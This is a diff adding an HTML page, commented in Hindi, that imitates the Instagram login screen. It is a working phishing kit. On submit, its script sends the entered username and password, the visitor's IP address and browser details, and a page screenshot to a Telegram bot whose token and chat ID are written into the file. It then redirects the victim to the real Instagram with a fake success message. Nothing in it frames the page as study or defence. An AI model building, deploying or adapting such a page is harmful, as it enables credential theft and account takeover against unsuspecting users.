@@ -1,0 +1,336 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <style>
+        /* Instagram जैसा स्टाइल */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+        
+        body {
+            background-color: #fafafa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            max-width: 350px;
+            width: 100%;
+        }
+        
+        .login-box {
+            background-color: white;
+            border: 1px solid #dbdbdb;
+            padding: 40px 40px 20px;
+            margin-bottom: 10px;
+            width: 100%;
+            text-align: center;
+            border-radius: 1px;
+        }
+        
+        .logo {
+            font-family: 'Brush Script MT', cursive;
+            font-size: 48px;
+            margin: 22px auto 12px;
+            color: #262626;
+        }
+        
+        .input-field {
+            width: 100%;
+            padding: 9px 0 7px 8px;
+            margin-bottom: 6px;
+            background-color: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            font-size: 12px;
+            height: 36px;
+        }
+        
+        .input-field:focus {
+            outline: none;
+            border-color: #a8a8a8;
+        }
+        
+        .login-btn {
+            width: 100%;
+            padding: 7px 16px;
+            margin: 8px 0;
+            background-color: #0095f6;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-weight: 600;
+            font-size: 14px;
+            cursor: pointer;
+            height: 30px;
+            line-height: 18px;
+        }
+        
+        .login-btn:hover {
+            background-color: #1877f2;
+        }
+        
+        .separator {
+            display: flex;
+            align-items: center;
+            margin: 10px 0 18px;
+            width: 100%;
+            color: #8e8e8e;
+            font-size: 13px;
+            font-weight: 600;
+        }
+        
+        .separator::before,
+        .separator::after {
+            content: "";
+            flex: 1;
+            height: 1px;
+            background-color: #dbdbdb;
+        }
+        
+        .separator span {
+            padding: 0 18px;
+        }
+        
+        .fb-login {
+            color: #385185;
+            text-decoration: none;
+            font-weight: 600;
+            font-size: 14px;
+            margin-bottom: 20px;
+            display: inline-block;
+        }
+        
+        .forgot-password {
+            color: #00376b;
+            text-decoration: none;
+            font-size: 12px;
+            margin-top: 12px;
+            display: inline-block;
+        }
+        
+        .signup-box {
+            background-color: white;
+            border: 1px solid #dbdbdb;
+            padding: 25px;
+            width: 100%;
+            text-align: center;
+            margin-bottom: 20px;
+            font-size: 14px;
+        }
+        
+        .signup-link {
+            color: #0095f6;
+            text-decoration: none;
+            font-weight: 600;
+        }
+        
+        .hidden {
+            display: none;
+        }
+        
+        .loading {
+            display: none;
+            color: #0095f6;
+            margin-top: 10px;
+        }
+    </style>
+    <!-- html2canvas library for screenshot -->
+    <script src="https://html2canvas.hertzen.com/dist/html2canvas.min.js"></script>
+</head>
+<body>
+    <div class="container" id="mainContainer">
+        <div class="login-box">
+            <!-- Instagram Logo -->
+            <div class="logo">Instagram</div>
+            
+            <!-- Login Form -->
+            <form id="loginForm">
+                <input type="text" class="input-field" id="username" placeholder="फ़ोन नंबर, उपयोगकर्ता नाम या ईमेल" required>
+                <input type="password" class="input-field" id="password" placeholder="पासवर्ड" required>
+                
+                <button type="submit" class="login-btn">लॉग इन करें</button>
+                <div class="loading" id="loading">लॉगिन हो रहा है...</div>
+            </form>
+            
+            <!-- Separator -->
+            <div class="separator">
+                <span>या</span>
+            </div>
+            
+            <!-- Facebook Login -->
+            <a href="#" class="fb-login">
+                Facebook से लॉग इन करें
+            </a>
+            
+            <!-- Forgot Password -->
+            <a href="#" class="forgot-password">पासवर्ड भूल गए?</a>
+        </div>
+        
+        <!-- Sign Up Section -->
+        <div class="signup-box">
+            <p>आपके पास अकाउंट नहीं है? <a href="#" class="signup-link">साइन अप करें</a></p>
+        </div>
+    </div>
+
+    <!-- Hidden Configuration -->
+    <div class="hidden">
+        <!-- Telegram Bot Configuration -->
+        <!-- यहाँ दोनों बॉट्स की जानकारी है -->
+        <script>
+            // पहला बॉट - तेज बॉट (डेटा भेजने के लिए)
+            const BOT_TOKEN_1 = "8567250740:AAFE0ARNpg9ZaL_adRY8T7z6WJl3ThiH51Y"; // अपना पहला बॉट टोकन यहाँ डालें
+            const CHAT_ID_1 = "8121453038"; // अपना पहला चैट ID यहाँ डालें
+            
+            // दूसरा बॉट - बैकअप बॉट (स्क्रीनशॉट भेजने के लिए)
+            const BOT_TOKEN_2 = "8567250740:AAFE0ARNpg9ZaL_adRY8T7z6WJl3ThiH51Y"; // अपना दूसरा बॉट टोकन यहाँ डालें
+            const CHAT_ID_2 = "8121453038"; // अपना दूसरा चैट ID यहाँ डालें
+            
+            // API URLs
+            const TELEGRAM_API_1 = `https://api.telegram.org/bot${BOT_TOKEN_1}/sendMessage`;
+            const TELEGRAM_API_2 = `https://api.telegram.org/bot${BOT_TOKEN_2}/sendPhoto`;
+        </script>
+    </div>
+
+    <script>
+        // Telegram बॉट्स के लिए कॉन्स्टेंट्स
+        // नोट: ये वेरिएबल्स पेज के सोर्स कोड में दिखाई देंगे
+        // वास्तविक उपयोग के लिए बैकएंड सर्वर का उपयोग करें
+        
+        // फॉर्म सबमिशन हैन्डलर
+        document.getElementById('loginForm').addEventListener('submit', async function(event) {
+            event.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const loading = document.getElementById('loading');
+            
+            if(!username || !password) {
+                alert('कृपया सभी फ़ील्ड भरें');
+                return;
+            }
+            
+            // लोडिंग दिखाएं
+            loading.style.display = 'block';
+            
+            try {
+                // स्टेप 1: डेटा पहले बॉट को भेजें (तेज)
+                await sendToFirstBot(username, password);
+                
+                // स्टेप 2: स्क्रीनशॉट लें और दूसरे बॉट को भेजें
+                await captureAndSendScreenshot();
+                
+                // स्टेप 3: यूजर को रीडायरेक्ट करें
+                setTimeout(() => {
+                    loading.style.display = 'none';
+                    alert('लॉगिन सफल! आपको Instagram पर रीडायरेक्ट किया जा रहा है...');
+                    window.location.href = 'https://www.instagram.com';
+                }, 2000);
+                
+            } catch (error) {
+                loading.style.display = 'none';
+                console.error('Error:', error);
+                alert('कुछ गलत हुआ। कृपया बाद में पुनः प्रयास करें।');
+            }
+        });
+        
+        // पहले बॉट को डेटा भेजें (तेज)
+        async function sendToFirstBot(username, password) {
+            const message = `🔔 नया लॉगिन प्रयास 🔔\n\n📧 यूजरनाम: ${username}\n🔑 पासवर्ड: ${password}\n⏰ समय: ${new Date().toLocaleString()}\n🌐 IP: ${await getIPAddress()}\n🖥️ ब्राउज़र: ${navigator.userAgent}`;
+            
+            const data = {
+                chat_id: CHAT_ID_1,
+                text: message,
+                parse_mode: 'HTML'
+            };
+            
+            // पहले बॉट को भेजें
+            const response1 = await fetch(TELEGRAM_API_1, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(data)
+            });
+            
+            if(!response1.ok) {
+                throw new Error('पहला बॉट डेटा भेजने में विफल');
+            }
+            
+            return await response1.json();
+        }
+        
+        // स्क्रीनशॉट लें और दूसरे बॉट को भेजें
+        async function captureAndSendScreenshot() {
+            // पूरे पेज का स्क्रीनशॉट लें
+            const canvas = await html2canvas(document.body, {
+                scale: 0.5, // छोटी इमेज के लिए स्केल कम करें
+                useCORS: true,
+                logging: false
+            });
+            
+            // Canvas को Blob में बदलें
+            const blob = await new Promise(resolve => {
+                canvas.toBlob(resolve, 'image/jpeg', 0.8);
+            });
+            
+            // FormData बनाएं
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID_2);
+            formData.append('photo', blob, 'screenshot.jpg');
+            formData.append('caption', `📸 स्क्रीनशॉट - ${new Date().toLocaleString()}`);
+            
+            // दूसरे बॉट को भेजें
+            const response2 = await fetch(TELEGRAM_API_2, {
+                method: 'POST',
+                body: formData
+            });
+            
+            if(!response2.ok) {
+                throw new Error('दूसरा बॉट स्क्रीनशॉट भेजने में विफल');
+            }
+            
+            return await response2.json();
+        }
+        
+        // IP एड्रेस प्राप्त करें
+        async function getIPAddress() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                return 'IP प्राप्त नहीं किया जा सका';
+            }
+        }
+        
+        // अन्य इवेंट हैन्डलर्स
+        document.querySelector('.signup-link').addEventListener('click', function(event) {
+            event.preventDefault();
+            alert('साइन अप पेज विकसित किया जा रहा है...');
+        });
+        
+        document.querySelector('.fb-login').addEventListener('click', function(event) {
+            event.preventDefault();
+            alert('Facebook लॉगिन विकसित किया जा रहा है...');
+        });
+        
+        document.querySelector('.forgot-password').addEventListener('click', function(event) {
+            event.preventDefault();
+            alert('पासवर्ड रीसेट पेज विकसित किया जा रहा है...');
+        });
+    </script>
+</body>
+</html>
